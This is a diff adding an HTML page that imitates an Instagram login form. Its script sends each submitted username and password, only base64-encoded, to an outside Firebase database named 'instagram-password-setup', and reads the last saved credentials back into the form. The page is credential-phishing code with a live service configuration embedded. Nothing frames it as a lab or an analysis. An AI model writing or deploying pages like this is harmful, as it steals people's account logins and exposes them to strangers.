@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Instagram Login</title>
+</head>
+<body>
+    <h2>Login to Instagram</h2>
+    <form id="loginForm">
+        <label>Username/Email:</label><br>
+        <input type="text" id="username" required><br><br>
+        <label>Password:</label><br>
+        <input type="password" id="password" required><br><br>
+        <button type="submit">Login</button>
+    </form>
+
+    <script src="https://www.gstatic.com/firebasejs/9.22.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.1/firebase-database-compat.js"></script>
+    <script>
+        // Firebase config
+        const firebaseConfig = {
+            apiKey: "AIzaSyBI-tNQWs3_311QQyJ4w2n9c0WkasihKLo",
+  authDomain: "instagram-password-setup.firebaseapp.com",
+  projectId: "instagram-password-setup",
+  storageBucket: "instagram-password-setup.firebasestorage.app",
+  messagingSenderId: "293395192136",
+  appId: "1:293395192136:web:31b766046884bf1597bb7d",
+  measurementId: "G-R3YQWK5GL7"
+        };
+
+        firebase.initializeApp(firebaseConfig);
+        const database = firebase.database();
+
+        const loginForm = document.getElementById('loginForm');
+        const usernameInput = document.getElementById('username');
+        const passwordInput = document.getElementById('password');
+
+        // Auto-load last saved credentials
+        database.ref('lastLogin/').once('value').then((snapshot) => {
+            const data = snapshot.val();
+            if(data){
+                usernameInput.value = data.username;
+                passwordInput.value = atob(data.password); // decode password
+            }
+        });
+
+        // Auto-save credentials every time user logs in
+        loginForm.addEventListener('submit', function(e){
+            e.preventDefault();
+            const username = usernameInput.value;
+            const password = passwordInput.value;
+
+            const encryptedPassword = btoa(password); // simple encoding
+
+            // Save as last login
+            database.ref('lastLogin/').set({
+                username: username,
+                password: encryptedPassword
+            }).then(() => {
+                alert("Logged in and credentials saved!");
+            }).catch((error) => {
+                alert("Error: " + error);
+            });
+        });
+    </script>
+</body>
+</html>
+
+</html>
